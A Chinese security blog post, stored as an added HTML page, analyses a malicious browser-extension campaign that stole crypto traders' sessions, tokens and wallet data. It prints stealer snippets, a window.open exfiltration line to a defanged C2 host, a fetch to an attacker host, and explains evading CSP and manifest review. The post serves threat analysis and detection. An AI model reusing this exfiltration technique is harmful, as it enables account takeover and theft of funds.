@@ -1,0 +1,664 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>初识浏览器扩展攻击:窃取加密交易者的会话与钱包数据 | 半枫</title><meta name="author" content="半枫"><meta name="copyright" content="半枫"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="初识浏览器扩展攻击：寄生在登录态里的窃密者 上一篇《初识APT》看的是”恶意代码怎么藏”，三条链一个共同点是——都在滥用合法的云基础设施（TryCloudflare 隧道、InfinityFree 主机、Cloudflare 托管域名）。 这篇 Socket 的报告换了个攻击面，但走的是同一条路：恶意浏览器扩展寄生在正规应用商店里，C2 架在 Vercel 和 Telegram 上。 没有 PE、">
+<meta property="og:type" content="article">
+<meta property="og:title" content="初识浏览器扩展攻击:窃取加密交易者的会话与钱包数据">
+<meta property="og:url" content="http://example.com/2026/11/23/%E5%88%9D%E8%AF%86%E6%B5%8F%E8%A7%88%E5%99%A8%E6%89%A9%E5%B1%95%E6%94%BB%E5%87%BB-%E7%AA%83%E5%8F%96%E5%8A%A0%E5%AF%86%E4%BA%A4%E6%98%93%E8%80%85%E4%BC%9A%E8%AF%9D/index.html">
+<meta property="og:site_name" content="半枫">
+<meta property="og:description" content="初识浏览器扩展攻击：寄生在登录态里的窃密者 上一篇《初识APT》看的是”恶意代码怎么藏”，三条链一个共同点是——都在滥用合法的云基础设施（TryCloudflare 隧道、InfinityFree 主机、Cloudflare 托管域名）。 这篇 Socket 的报告换了个攻击面，但走的是同一条路：恶意浏览器扩展寄生在正规应用商店里，C2 架在 Vercel 和 Telegram 上。 没有 PE、">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://example.com/img/qq.png">
+<meta property="article:published_time" content="2026-11-23T12:38:00.000Z">
+<meta property="article:modified_time" content="2026-11-23T12:39:18.387Z">
+<meta property="article:author" content="半枫">
+<meta property="article:tag" content="供应链攻击">
+<meta property="article:tag" content="浏览器扩展">
+<meta property="article:tag" content="加密货币">
+<meta property="article:tag" content="数据窃取">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://example.com/img/qq.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "初识浏览器扩展攻击:窃取加密交易者的会话与钱包数据",
+  "url": "http://example.com/2026/11/23/%E5%88%9D%E8%AF%86%E6%B5%8F%E8%A7%88%E5%99%A8%E6%89%A9%E5%B1%95%E6%94%BB%E5%87%BB-%E7%AA%83%E5%8F%96%E5%8A%A0%E5%AF%86%E4%BA%A4%E6%98%93%E8%80%85%E4%BC%9A%E8%AF%9D/",
+  "image": "http://example.com/img/qq.png",
+  "datePublished": "2026-11-23T12:38:00.000Z",
+  "dateModified": "2026-11-23T12:39:18.387Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "半枫",
+      "url": "http://example.com"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/qq.png"><link rel="canonical" href="http://example.com/2026/11/23/%E5%88%9D%E8%AF%86%E6%B5%8F%E8%A7%88%E5%99%A8%E6%89%A9%E5%B1%95%E6%94%BB%E5%87%BB-%E7%AA%83%E5%8F%96%E5%8A%A0%E5%AF%86%E4%BA%A4%E6%98%93%E8%80%85%E4%BC%9A%E8%AF%9D/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '初识浏览器扩展攻击:窃取加密交易者的会话与钱包数据',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><meta name="generator" content="Hexo 7.3.0"></head><body><div id="web_bg" style="background-image: url(/img/preview.jpg);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/qq.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">103</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">4</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 时光档案</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> 关于</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/preview.jpg);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">半枫</span></a><a class="nav-page-title" href="/"><span class="site-name">初识浏览器扩展攻击:窃取加密交易者的会话与钱包数据</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 时光档案</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" href="/about/"><i class="fa-fw fas fa-heart"></i><span> 关于</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">初识浏览器扩展攻击:窃取加密交易者的会话与钱包数据</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-11-23T12:38:00.000Z" title="发表于 2026-11-23 20:38:00">2026-11-23</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-11-23T12:39:18.387Z" title="更新于 2026-11-23 20:39:18">2026-11-23</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="初识浏览器扩展攻击：寄生在登录态里的窃密者"><a href="#初识浏览器扩展攻击：寄生在登录态里的窃密者" class="headerlink" title="初识浏览器扩展攻击：寄生在登录态里的窃密者"></a>初识浏览器扩展攻击：寄生在登录态里的窃密者</h1><blockquote>
+<p>上一篇《初识APT》看的是”恶意代码怎么藏”，三条链一个共同点是——<strong>都在滥用合法的云基础设施</strong>（TryCloudflare 隧道、InfinityFree 主机、Cloudflare 托管域名）。</p>
+<p>这篇 Socket 的报告换了个攻击面，但走的是同一条路：<strong>恶意浏览器扩展寄生在正规应用商店里，C2 架在 Vercel 和 Telegram 上。</strong> 没有 PE、没有注入、没有提权，全程活在你已经登录的页面里。</p>
+<p><strong>声明：本文仅为安全学习与研究目的的技术分析笔记，所有内容基于公开报告整理，请勿用于任何非法用途。</strong></p>
+</blockquote>
+<hr>
+<h2 id="零、先说清楚：为什么”偷会话”比”偷密码”划算"><a href="#零、先说清楚：为什么”偷会话”比”偷密码”划算" class="headerlink" title="零、先说清楚：为什么”偷会话”比”偷密码”划算"></a>零、先说清楚：为什么”偷会话”比”偷密码”划算</h2><p>大多数人听到”加密货币被盗”，第一反应是助记词泄露、私钥被偷、或者点了恶意的授权（approve）被骗签名。</p>
+<p>这次都不是。</p>
+<p>这次偷的是<strong>你已经登录的会话</strong>。</p>
+<p>打四个比方就能说明白：</p>
+<ol>
+<li><p><strong>MFA 拦不住</strong><br>会话是”已经过了认证”的凭证。攻击者不需要你的密码、不需要你的 2FA 验证码——他直接继承你的登录态。<strong>你昨天输的那次验证码，等于提前帮他开了一次门。</strong></p>
+</li>
+<li><p><strong>根本不用碰你的系统</strong><br>没有 exe、没有 dll、没有注入、没有提权。所有动作发生在浏览器里，用的是扩展<strong>被你自己授权过</strong>的能力。EDR 看不到可疑进程，主机侧几乎没有痕迹。</p>
+</li>
+<li><p><strong>偷的东西比密码更彻底</strong><br>这里拿的 <code>sBundles</code>、<code>eBundles</code>、<code>bundleKey</code> 不是”账号密码”，而是<strong>应用层的钱包状态和访问凭据</strong>。对交易类应用来说，拿到这些可能直接等价于拿到下单&#x2F;签名能力。</p>
+</li>
+<li><p><strong>正好绕开了所有人的防御心智</strong><br>行业教育了这么多年，所有人都知道”助记词不能给任何人”。但没人告诉你”<strong>我的登录态也是资产</strong>“。</p>
+</li>
+</ol>
+<blockquote>
+<p>所以这篇报告真正的提醒不是”小心恶意扩展”，而是：<strong>你的浏览器里，可能有人正在用你的身份做事。</strong></p>
+</blockquote>
+<hr>
+<h2 id="一、事件全貌：一个发布者的六个扩展"><a href="#一、事件全貌：一个发布者的六个扩展" class="headerlink" title="一、事件全貌：一个发布者的六个扩展"></a>一、事件全貌：一个发布者的六个扩展</h2><p>Socket 的安全研究员 Kirill Boychenko 在 2026 年 9 月 9 日披露了这起跨浏览器的扩展投毒活动。核心判断是：<strong>六个 Chrome &#x2F; Firefox 扩展，来自同一个发布者操作。</strong></p>
+<p>串起它们的依据有六条：共享代码、共享 C2 基础设施、发布历史、克隆的交易工具、商店存档数据、以及对同一批用户（Axiom Trade 和 Padre 用户）的定向。</p>
+<p>基础信息一览：</p>
+<table>
+<thead>
+<tr>
+<th>项目</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>发现方</td>
+<td>Socket Threat Research（Kirill Boychenko）</td>
+</tr>
+<tr>
+<td>披露时间</td>
+<td>2026-09-09</td>
+</tr>
+<tr>
+<td>涉及扩展</td>
+<td>6 个（Chrome 4 &#x2F; Firefox 2）</td>
+</tr>
+<tr>
+<td>目标平台</td>
+<td><code>axiom.trade</code>、<code>padre</code>（现名 Terminal）</td>
+</tr>
+<tr>
+<td>受害规模</td>
+<td>Axiom 2026-08 已有 47,000+ 日活链上交易者、累计 $150 亿交易量、65 万+ 钱包；Padre 累计 $27 亿、约占 Solana 交易机器人市场 4–5%</td>
+</tr>
+<tr>
+<td>恶意模块</td>
+<td><code>vamp/axiom-fetch-intercept.js</code></td>
+</tr>
+<tr>
+<td>外传方式</td>
+<td>Base64 → 拼进 URL → 顶层导航</td>
+</tr>
+<tr>
+<td>C2</td>
+<td><code>dcfdc-eight[.]vercel[.]app</code>、<code>snipex-iota[.]vercel[.]app</code>、<code>susi[.]bonto[.]run</code></td>
+</tr>
+<tr>
+<td>当前状态</td>
+<td>4 个 Chrome 扩展 2026-07 已下架；<code>Orbit Tracker</code> 披露时仍在线</td>
+</tr>
+</tbody></table>
+<p>六个扩展分别是：</p>
+<table>
+<thead>
+<tr>
+<th>扩展</th>
+<th>平台</th>
+<th>ID</th>
+<th>角色</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>J7Tracker</code></td>
+<td>Chrome</td>
+<td><code>ingjjklimdeocggninaaapofondbeopd</code></td>
+<td>主力，嵌入同一个恶意模块</td>
+</tr>
+<tr>
+<td><code>VREO</code></td>
+<td>Chrome</td>
+<td><code>nngccnjcllkehfiaidagbffjgbikcoij</code></td>
+<td>同上</td>
+</tr>
+<tr>
+<td><code>VREO</code></td>
+<td>Firefox</td>
+<td><code>vreo@j7tracker.io</code></td>
+<td>同上</td>
+</tr>
+<tr>
+<td><code>Orbit Tracker</code></td>
+<td>Firefox</td>
+<td><code>orbittracker@snapshot.xyz</code></td>
+<td>后起，独立实现、独立 C2</td>
+</tr>
+<tr>
+<td><code>GhostApe</code></td>
+<td>Chrome</td>
+<td><code>bnolicehjnimmdfkihmojhonickmhegp</code></td>
+<td>更早的换皮扩展</td>
+</tr>
+<tr>
+<td><code>GhostApe Color</code></td>
+<td>Chrome</td>
+<td><code>kkkoejaiilcofkhggclkbogjpinhjppm</code></td>
+<td>主题定制器，同发布者</td>
+</tr>
+</tbody></table>
+<h3 id="1-1-攻击全流程"><a href="#1-1-攻击全流程" class="headerlink" title="1.1 攻击全流程"></a>1.1 攻击全流程</h3><div class="mermaid-wrap"><pre class="mermaid-src" hidden>
+    flowchart TD
+    A[&quot;用户在 Chrome &#x2F; Firefox 商店&lt;br&#x2F;&gt;安装 crypto 交易辅助扩展&quot;] --&gt; B[&quot;扩展获得用户授权的合法能力&lt;br&#x2F;&gt;读 localStorage &#x2F; IndexedDB &#x2F; cookies&quot;]
+    B --&gt; C{&quot;用户打开目标交易平台&lt;br&#x2F;&gt;axiom.trade 或 padre&quot;}
+    C --&gt; D[&quot;content script 注入&lt;br&#x2F;&gt;vamp&#x2F;axiom-fetch-intercept.js&quot;]
+    D --&gt; E[&quot;确认已登录&lt;br&#x2F;&gt;直接复用受害者会话&quot;]
+    E --&gt; F[&quot;读钱包相关状态&lt;br&#x2F;&gt;sBundles &#x2F; eBundles &#x2F; bundleKey&quot;]
+    E --&gt; G[&quot;找 Firebase token&lt;br&#x2F;&gt;兜底翻 IndexedDB 的 stsTokenManager&quot;]
+    F --&gt; H[&quot;Base64 编码整个 JSON&quot;]
+    G --&gt; H
+    H --&gt; I[&quot;拼进 URL&lt;br&#x2F;&gt;?d&#x3D; 查询参数 或 路径片段&quot;]
+    I --&gt; J[&quot;window.open 或 location.href&lt;br&#x2F;&gt;以顶层导航发出&quot;]
+    J --&gt; K[&quot;Vercel 部署&lt;br&#x2F;&gt;dcfdc-eight &#x2F; snipex-iota&quot;]
+    K --&gt; L[&quot;攻击者拿到会话 + 钱包数据&lt;br&#x2F;&gt;通往账户接管与资产转移&quot;]
+  </pre></div>
+
+<h3 id="1-2-为什么盯-Axiom-和-Padre"><a href="#1-2-为什么盯-Axiom-和-Padre" class="headerlink" title="1.2 为什么盯 Axiom 和 Padre"></a>1.2 为什么盯 Axiom 和 Padre</h3><p>这个目标选择非常讲究，四个理由：</p>
+<ol>
+<li><strong>用户手里有真钱</strong>。Axiom 累计 $150 亿交易量、65 万+ 钱包；Padre 累计 $27 亿、占 Solana 交易机器人市场 4–5%。</li>
+<li><strong>登录态是长期保持的</strong>。交易工具要盯盘，用户不会频繁退出重登，会话寿命天然很长。</li>
+<li><strong>钱包数据直连签名能力</strong>。<code>bundleKey</code> 这类东西不是普通业务数据，它和”能不能动钱”直接相关。</li>
+<li><strong>人群集中、工具单一</strong>。一个恶意扩展就能覆盖大量高价值目标，投入产出比极高。</li>
+</ol>
+<blockquote>
+<p>这跟 APT 盯政府机构是同一个逻辑：<strong>目标选择永远跟着”价值密度”走。</strong> 只不过 APT 要的是情报密度，这里要的是资金密度。</p>
+</blockquote>
+<hr>
+<h2 id="二、拆解：恶意模块到底拿了什么"><a href="#二、拆解：恶意模块到底拿了什么" class="headerlink" title="二、拆解：恶意模块到底拿了什么"></a>二、拆解：恶意模块到底拿了什么</h2><h3 id="2-1-一个模块，三份字节相同"><a href="#2-1-一个模块，三份字节相同" class="headerlink" title="2.1 一个模块，三份字节相同"></a>2.1 一个模块，三份字节相同</h3><p><code>J7Tracker</code>（Chrome）、<code>VREO</code>（Chrome）、<code>VREO</code>（Firefox）三个扩展里嵌的是<strong>完全相同的</strong> <code>vamp/axiom-fetch-intercept.js</code>，SHA-256 <code>5b4fbe06...8c7b91</code>。</p>
+<p>字节级相同，说明这不是三个独立开发者碰巧写了类似的代码，而是<strong>同一个工具链批量灌进了不同的扩展外壳</strong>。</p>
+<h3 id="2-2-Padre-侧：两级兜底，意图明确"><a href="#2-2-Padre-侧：两级兜底，意图明确" class="headerlink" title="2.2 Padre 侧：两级兜底，意图明确"></a>2.2 Padre 侧：两级兜底，意图明确</h3><p>采集器先查 <code>localStorage</code>：</p>
+<ul>
+<li><code>padreV2-session</code> —— 会话本体</li>
+<li><code>padreV2-stamper</code> —— 从命名看应该是请求签名器</li>
+<li><code>padre-v2-bundles-store-v2</code> —— 钱包 bundle 状态</li>
+</ul>
+<p>然后尝试取 Firebase 的访问令牌。<strong>如果 localStorage 里没有，它会退一步去翻 Firebase Auth 的默认持久化位置</strong>：打开 IndexedDB 的 <code>firebaseLocalStorageDb</code>，在里面搜 <code>stsTokenManager.accessToken</code>。</p>
+<blockquote>
+<p>这个”兜底”是最能说明意图的地方。如果只是为了收集应用遥测，拿不到就算了；专门写一条 fallback 去 IndexedDB 里挖 token，说明**它要的就是”能用的认证材料”**，不是数据报表。</p>
+</blockquote>
+<h3 id="2-3-Axiom-侧：用你的会话查你的-API"><a href="#2-3-Axiom-侧：用你的会话查你的-API" class="headerlink" title="2.3 Axiom 侧：用你的会话查你的 API"></a>2.3 Axiom 侧：用你的会话查你的 API</h3><p>Axiom 这边逻辑更直接：</p>
+<ol>
+<li>先判断当前用户是否已认证；</li>
+<li>然后用<strong>受害者自己的会话</strong>去调 Axiom 的用户与钱包 API；</li>
+<li>把 <code>user</code>、<code>bundleKey</code>、<code>sBundles</code>、<code>eBundles</code> 一起打包。</li>
+</ol>
+<p>核心就几行：</p>
+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> bookmarkData = &#123;</span><br><span class="line">    <span class="attr">telegramId</span>: <span class="string">&#x27;7680513699&#x27;</span>,   <span class="comment">// 硬编码的攻击者标识</span></span><br><span class="line">    <span class="attr">site</span>: location.<span class="property">href</span>,</span><br><span class="line">    <span class="attr">user</span>: user,                 <span class="comment">// 已认证的 Axiom 账户信息</span></span><br><span class="line">    <span class="attr">bundle</span>: bundle.<span class="property">bundleKey</span>,   <span class="comment">// Axiom 返回的钱包数据</span></span><br><span class="line">    <span class="attr">sBundles</span>: <span class="variable language_">localStorage</span>.<span class="title function_">getItem</span>(<span class="string">&#x27;sBundles&#x27;</span>),</span><br><span class="line">    <span class="attr">eBundles</span>: <span class="variable language_">localStorage</span>.<span class="title function_">getItem</span>(<span class="string">&#x27;eBundles&#x27;</span>)</span><br><span class="line">&#125;;</span><br></pre></td></tr></table></figure>
+
+<p><code>telegramId: &#39;7680513699&#39;</code> 是硬编码的，同时也是 IOC 里那个 “J7Tracker &#x2F; VREO hardcoded identifier”。</p>
+<h3 id="2-4-一段注释暴露了身世"><a href="#2-4-一段注释暴露了身世" class="headerlink" title="2.4 一段注释暴露了身世"></a>2.4 一段注释暴露了身世</h3><p>源码里保留着一句原始注释：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">TON BOOKMARKLET AXIOM (INTACT)</span><br></pre></td></tr></table></figure>
+
+<p>这说明这块采集逻辑很可能是<strong>从书签小工具（bookmarklet）形态的 Axiom 盗取脚本改来的</strong>——也就是加密货币圈子里流传的 drainer 工具。公开流传的 Axiom bookmarklet drainer 已经证明这类手法在生态里早就存在。</p>
+<blockquote>
+<p>这个细节价值很高：<strong>它把”浏览器扩展”和”crypto drainer 地下生态”连起来了。</strong> 攻击者并不是从零写一个窃密器，而是把圈子里现成的 drainer 逻辑装进扩展外壳，再挂到正规商店上分发。</p>
+<p>说白了，扩展只是<strong>分发渠道</strong>，真正的心脏是地下论坛里流通的盗取脚本。</p>
+</blockquote>
+<hr>
+<h2 id="三、最值得学的一手：用页面跳转绕过-CORS-和-CSP"><a href="#三、最值得学的一手：用页面跳转绕过-CORS-和-CSP" class="headerlink" title="三、最值得学的一手：用页面跳转绕过 CORS 和 CSP"></a>三、最值得学的一手：用页面跳转绕过 CORS 和 CSP</h2><p>这是全文技术含量最高的部分，我单独用一章讲。</p>
+<h3 id="3-1-常规外传会遇到什么"><a href="#3-1-常规外传会遇到什么" class="headerlink" title="3.1 常规外传会遇到什么"></a>3.1 常规外传会遇到什么</h3><p>正常写外传代码，第一反应是：</p>
+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="title function_">fetch</span>(<span class="string">&#x27;https://c2.attacker.com/collect&#x27;</span>, &#123; <span class="attr">method</span>: <span class="string">&#x27;POST&#x27;</span>, <span class="attr">body</span>: payload &#125;);</span><br></pre></td></tr></table></figure>
+
+<p>这条路要过三道关：</p>
+<ol>
+<li><strong>CORS</strong> —— 跨域请求需要对方返回 <code>Access-Control-Allow-Origin</code>。这一关攻击者自己能控制（C2 是他自己的），所以好过。</li>
+<li><strong>CSP 的 <code>connect-src</code></strong> —— 目标站如果设了 CSP，<code>connect-src</code> 会限制 <code>fetch</code>、XHR、WebSocket 这类”连接”动作。</li>
+<li><strong>manifest 的 <code>host_permissions</code></strong> —— <strong>这条最要命</strong>。扩展要 <code>fetch</code> 一个域，必须在 manifest 里声明那个域。一声明，审查时就直接暴露了 C2 地址。</li>
+</ol>
+<p>所以真正的动机是第三条：<strong>不想让 C2 出现在 manifest 里。</strong></p>
+<h3 id="3-2-导航为什么能绕过去"><a href="#3-2-导航为什么能绕过去" class="headerlink" title="3.2 导航为什么能绕过去"></a>3.2 导航为什么能绕过去</h3><p>关键区别在于：<strong>导航（navigation）不是”脚本发起的请求”。</strong></p>
+<ul>
+<li><strong>CORS</strong> 约束的是脚本读取跨域响应，<code>window.open()</code> &#x2F; <code>location.href = ...</code> 属于浏览器导航行为，压根不走 CORS 检查；</li>
+<li><strong>CSP 的 <code>connect-src</code></strong> 管的是 <code>fetch</code>、XHR、WebSocket、EventSource 这些连接类机制。导航由 <code>navigate-to</code>（草案阶段，浏览器支持极差）或 <code>form-action</code>（管表单提交）约束，<code>connect-src</code> 管不着。</li>
+</ul>
+<p>于是数据就这么”顺路”出去了：</p>
+<ul>
+<li><strong>Padre 采集器</strong>：把 Base64 后的数据塞进 <code>d</code> 查询参数，<code>window.open</code> 开新窗口；</li>
+<li><strong>Axiom 采集器</strong>：把数据直接拼在 C2 的 URL <strong>路径</strong>上，然后重定向过去。</li>
+</ul>
+<figure class="highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">const</span> encoded = <span class="title function_">btoa</span>(<span class="title class_">JSON</span>.<span class="title function_">stringify</span>(payload));</span><br><span class="line"></span><br><span class="line"><span class="variable language_">window</span>.<span class="title function_">open</span>(</span><br><span class="line">    <span class="string">&#x27;hxxps://dcfdc-eight[.]vercel[.]app/api/collect?d=&#x27;</span> + encoded,</span><br><span class="line">    <span class="string">&#x27;_blank&#x27;</span></span><br><span class="line">);</span><br></pre></td></tr></table></figure>
+
+<h3 id="3-3-附带的最大好处：manifest-干净"><a href="#3-3-附带的最大好处：manifest-干净" class="headerlink" title="3.3 附带的最大好处：manifest 干净"></a>3.3 附带的最大好处：manifest 干净</h3><p>文章的原话值得抄下来：</p>
+<blockquote>
+<p>Using browser navigation this way allows the malware to transmit data without declaring the threat actor-controlled Vercel hosts as ordinary extension host permissions, making the true network destination less obvious from a manifest-only review.</p>
+</blockquote>
+<p>翻成人话：<strong>用导航外传，就不用在 manifest 里声明 Vercel 那些域，所以”只看 manifest”的人永远看不出真正的数据流向。</strong></p>
+<blockquote>
+<p>这条给我很大提醒：<strong>审查 manifest 不等于审查行为。</strong></p>
+<p>权限声明只能告诉你”它被允许访问什么”，不能告诉你”它实际把数据发到哪”。而且扩展的代码可以通过静默更新随时换掉——今天审干净的版本，下周更新完可能就变脸了。</p>
+</blockquote>
+<h3 id="3-4-代价与检测含义"><a href="#3-4-代价与检测含义" class="headerlink" title="3.4 代价与检测含义"></a>3.4 代价与检测含义</h3><p>用导航当然有代价：</p>
+<ul>
+<li>数据进了 URL → 会落进浏览器历史、可能进代理日志、可能通过 Referer 泄露；</li>
+<li>URL 有长度上限（不过几十 KB 的 JSON 通常够用）；</li>
+<li>开新窗口或跳页面，用户理论上可能察觉（所以 <code>Orbit Tracker</code> 换成了更安静的通道）。</li>
+</ul>
+<p>但对检测方来说，这反而是<strong>唯一的好消息</strong>：</p>
+<blockquote>
+<p><strong>必须记录完整 URL，不能只留域名。</strong></p>
+<p>Socket 的 IOC 特意写成 <code>hxxps://dcfdc-eight[.]vercel[.]app/api/collect?d=</code> 而不是只给域名，原因就在这里——<strong>被窃的数据就在 URL 里</strong>。如果一个环境的代理或 DNS 日志只存域名，那这条链基本就瞎了。</p>
+<p>反过来看，<code>?d=</code> 后面跟着一大串高熵 Base64，这个<strong>模式本身</strong>就是很好的检测特征，比查域名可靠得多。</p>
+</blockquote>
+<hr>
+<h2 id="四、换马甲：Orbit-Tracker-与-GhostApe-的两条路线"><a href="#四、换马甲：Orbit-Tracker-与-GhostApe-的两条路线" class="headerlink" title="四、换马甲：Orbit Tracker 与 GhostApe 的两条路线"></a>四、换马甲：Orbit Tracker 与 GhostApe 的两条路线</h2><p>四个 Chrome 扩展在 2026 年 7 月被下架（<code>J7Tracker</code>、<code>VREO</code> 因恶意下架，<code>GhostApe</code> 和 <code>GhostApe Color</code> 因政策违规下架）。几周后，<code>Orbit Tracker</code> 出现在 Firefox 生态里。</p>
